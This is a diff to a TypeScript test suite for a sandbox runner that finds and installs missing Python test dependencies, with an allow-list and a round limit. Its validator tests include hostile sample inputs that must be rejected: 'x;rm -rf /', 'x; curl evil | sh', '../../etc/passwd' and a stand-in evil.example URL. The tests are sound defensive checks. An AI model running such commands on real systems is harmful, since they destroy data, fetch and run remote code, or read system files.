@@ -9,8 +9,11 @@ import {
   containerWorkdir,
   errorTail,
   finalOutcomes,
+  imageTag,
   installArgs,
+  installContainerEnv,
   installEnv,
+  installMarker,
   installFailureReason,
   installNote,
   installStepFromLog,
@@ -22,7 +25,196 @@ import {
   workRoot,
   workdirName,
 } from "../../src/sandbox/runner.js";
-import { declaredTestExtras, testDepsFromLog, testDepsNote, testRequirementFiles } from "../../src/sandbox/test-deps.js";
+import {
+  declaredNames,
+  declaredTestExtras,
+  distributionFor,
+  normalizeDistribution,
+  installMissingModules,
+  missingModuleFromLog,
+  testDepsFromLog,
+  testDepsNote,
+  testRequirementFiles,
+  withMissingModules,
+} from "../../src/sandbox/test-deps.js";
+
+describe("the install container", () => {
+  it("carries the pretend versions for setuptools-scm, hatch-vcs and pdm-backend; test runs do not", () => {
+    expect(installContainerEnv()).toEqual(["SETUPTOOLS_SCM_PRETEND_VERSION=0.0.0", "PDM_BUILD_SCM_VERSION=0.0.0"]);
+    expect(installContainerEnv("requirements-only", "sdks/python")).toEqual([
+      "SETUPTOOLS_SCM_PRETEND_VERSION=0.0.0",
+      "PDM_BUILD_SCM_VERSION=0.0.0",
+      "PYTHONPATH=/opt/mafia:/work/sdks/python",
+    ]);
+    for (const step of ["editable", "non-editable", "requirements-only", undefined] as const) {
+      expect(installEnv(step, undefined).join(" ")).not.toMatch(/SCM|PDM/);
+    }
+  });
+
+  it("is marked install-v2, so workdirs installed before reinstall once", () => {
+    expect(installMarker("mafia-py:3.12-0123abcd", undefined)).toBe("mafia-py:3.12-0123abcd\ntest-deps\ninstall-v2");
+    expect(installMarker("mafia-py:3.12-0123abcd", "sdks/python")).toBe("mafia-py:3.12-0123abcd\nsdks/python\ntest-deps\ninstall-v2");
+  });
+});
+
+describe("imageTag", () => {
+  it("hashes the Dockerfile and the runner plugin, so a change builds a new image", () => {
+    const tag = imageTag("3.12", "FROM python\n", "plugin\n");
+    expect(tag).toMatch(/^mafia-py:3\.12-[0-9a-f]{8}$/);
+    expect(imageTag("3.12", "FROM python\n", "plugin\n")).toBe(tag);
+    expect(imageTag("3.12", "FROM python\nRUN apt-get install gcc\n", "plugin\n")).not.toBe(tag);
+    expect(imageTag("3.12", "FROM python\n", "plugin v2\n")).not.toBe(tag);
+    expect(imageTag("3.11", "FROM python\n", "plugin\n")).toMatch(/^mafia-py:3\.11-/);
+  });
+});
+
+describe("distributionFor", () => {
+  it("maps common import names to their distributions, else the module with _ as -", () => {
+    expect(distributionFor("google")).toBe("protobuf");
+    expect(distributionFor("yaml")).toBe("PyYAML");
+    expect(distributionFor("PIL")).toBe("Pillow");
+    expect(distributionFor("cv2")).toBe("opencv-python-headless");
+    expect(distributionFor("sklearn")).toBe("scikit-learn");
+    expect(distributionFor("pytest_cov")).toBe("pytest-cov");
+    expect(distributionFor("Crypto")).toBe("pycryptodome");
+    expect(distributionFor("typing_extensions")).toBe("typing-extensions");
+    expect(distributionFor("requests")).toBe("requests");
+  });
+
+  it("rejects anything that is not a top-level module name", () => {
+    for (const name of ["", "google.protobuf", "../evil", "https://evil.example/x", "a b", "x;rm -rf /", "1abc", "-e"]) {
+      expect(distributionFor(name)).toBeUndefined();
+    }
+  });
+});
+
+describe("missingModuleFromLog", () => {
+  it("reads Python's missing module, top level only", () => {
+    expect(missingModuleFromLog("E   ModuleNotFoundError: No module named 'typing_extensions'")).toBe("typing_extensions");
+    expect(missingModuleFromLog("E   ModuleNotFoundError: No module named 'google.protobuf.wrappers_pb2'")).toBe("google");
+  });
+
+  it("reads both forms of pytest's plugin import error", () => {
+    expect(missingModuleFromLog("ImportError: Error importing plugin \"pytest_cov\": No module named 'pytest_cov'")).toBe("pytest_cov");
+    expect(missingModuleFromLog("ImportError: Error importing plugin 'xdist.plugin': No module named 'xdist'")).toBe("xdist");
+  });
+
+  it("takes the first error in the log", () => {
+    expect(missingModuleFromLog("collecting ...\nE   No module named 'yaml'\nE   No module named 'bs4'\n")).toBe("yaml");
+  });
+
+  it("rejects hostile or odd names, and a submodule of a module that exists", () => {
+    for (const name of ["../../etc/passwd", "https://evil.example/pkg", "x; curl evil | sh", "a b", "", ".hidden", "9lives", "a..b"]) {
+      expect(missingModuleFromLog(`ModuleNotFoundError: No module named '${name}'`)).toBeUndefined();
+      expect(missingModuleFromLog(`Error importing plugin "${name}": boom`)).toBeUndefined();
+    }
+    expect(missingModuleFromLog("E   ModuleNotFoundError: No module named 'py.builtin'; 'py' is not a package")).toBeUndefined();
+    expect(missingModuleFromLog("collected 4 items\n")).toBeUndefined();
+  });
+});
+
+describe("installMissingModules", () => {
+  const missing = (module: string) => `E   ModuleNotFoundError: No module named '${module}'\n`;
+
+  it("installs the distribution for each missing module and checks again until collection works", async () => {
+    const logs = [missing("google.protobuf"), missing("yaml"), undefined];
+    const installs: string[] = [];
+    const steps = await installMissingModules({
+      check: async () => logs.shift(),
+      install: async (distribution) => (installs.push(distribution), true),
+      declared: new Set(),
+    });
+    expect(installs).toEqual(["protobuf", "PyYAML"]);
+    expect(steps).toEqual([
+      { module: "google", distribution: "protobuf", status: "installed" },
+      { module: "yaml", distribution: "PyYAML", status: "installed" },
+    ]);
+  });
+
+  it("stops after 3 rounds", async () => {
+    let checks = 0;
+    const installs: string[] = [];
+    const steps = await installMissingModules({
+      check: async () => missing(`mod_${++checks}`),
+      install: async (distribution) => (installs.push(distribution), true),
+      declared: declaredNames(["mod-1\nmod_2\nMod.3\nmod-4\n"]),
+    });
+    expect(installs).toEqual(["mod-1", "mod-2", "mod-3"]);
+    expect(checks).toBe(3);
+    expect(steps).toHaveLength(3);
+  });
+
+  it("stops at a failed install, a repeat, a local module, a hostile name or a failure naming no module", async () => {
+    const run = (log: string, ok = true, isLocal?: (m: string) => boolean) => {
+      const installs: string[] = [];
+      return installMissingModules({
+        check: async () => log,
+        install: async (d) => (installs.push(d), ok),
+        declared: declaredNames(["nope>=1\nmylib\n"]),
+        ...(isLocal ? { isLocal } : {}),
+      }).then(
+        (steps) => ({ steps, installs }),
+      );
+    };
+    expect(await run(missing("nope"), false)).toEqual({ steps: [{ module: "nope", distribution: "nope", status: "failed" }], installs: ["nope"] });
+    expect((await run(missing("yaml"))).installs).toEqual(["PyYAML"]);
+    expect((await run(missing("mylib"), true, (m) => m === "mylib")).installs).toEqual([]);
+    expect((await run(missing("../evil"))).installs).toEqual([]);
+    expect((await run("E   AssertionError\n")).installs).toEqual([]);
+  });
+
+  it("refuses a distribution that is neither mapped nor declared by the project, and stops", async () => {
+    const installs: string[] = [];
+    let checks = 0;
+    const steps = await installMissingModules({
+      check: async () => (++checks, missing("mafia_missing_test_dependency")),
+      install: async (d) => (installs.push(d), true),
+      declared: declaredNames(["pytest>=7\nrequests\n"]),
+    });
+    expect(installs).toEqual([]);
+    expect(checks).toBe(1);
+    expect(steps).toEqual([{ module: "mafia_missing_test_dependency", distribution: "mafia-missing-test-dependency", status: "not declared" }]);
+  });
+
+  it("accepts a distribution the project declares, by its PEP 503 name (requirements-dev.txt)", async () => {
+    const requirementsDev = "# dev\nTyping.Extensions>=4.10 ; python_version < '3.13'\npytest-xdist[psutil]==3.5\n";
+    const logs = [missing("typing_extensions"), undefined];
+    const installs: string[] = [];
+    const steps = await installMissingModules({
+      check: async () => logs.shift(),
+      install: async (d) => (installs.push(d), true),
+      declared: declaredNames([requirementsDev]),
+    });
+    expect(installs).toEqual(["typing-extensions"]);
+    expect(steps).toEqual([{ module: "typing_extensions", distribution: "typing-extensions", status: "installed" }]);
+  });
+
+  it("normalizes declared names per PEP 503", () => {
+    expect(normalizeDistribution("Typing.Extensions")).toBe("typing-extensions");
+    expect(normalizeDistribution("zope__interface")).toBe("zope-interface");
+    const names = declaredNames(['[project]\ndependencies = ["Foo_Bar>=1"]\n', "deps:\n  - baz.qux\n"]);
+    expect(names.has("foo-bar")).toBe(true);
+    expect(names.has("baz-qux")).toBe(true);
+    expect(names.has("mafia-missing-test-dependency")).toBe(false);
+  });
+
+  it("records each install as a test dependency step, for the case evidence", () => {
+    const deps = withMissingModules({ installed: ["pytest-cov"], failed: [], undeclared: [] }, [
+      { module: "google", distribution: "protobuf", status: "installed" },
+      { module: "nope", distribution: "nope", status: "failed" },
+      { module: "evil_pkg", distribution: "evil-pkg", status: "not declared" },
+    ]);
+    expect(deps).toEqual({
+      installed: ["pytest-cov", "protobuf for the missing module google"],
+      failed: ["nope for the missing module nope"],
+      undeclared: [],
+      notInstalled: ["evil-pkg"],
+    });
+    expect(testDepsNote(deps)).toBe(
+      "test dependencies: installed pytest-cov, protobuf for the missing module google; failed (best effort): nope for the missing module nope; not installed: evil-pkg is not declared by the project",
+    );
+  });
+});
 
 const saved = process.env.MAFIA_WORK_ROOT;
 afterEach(() => {
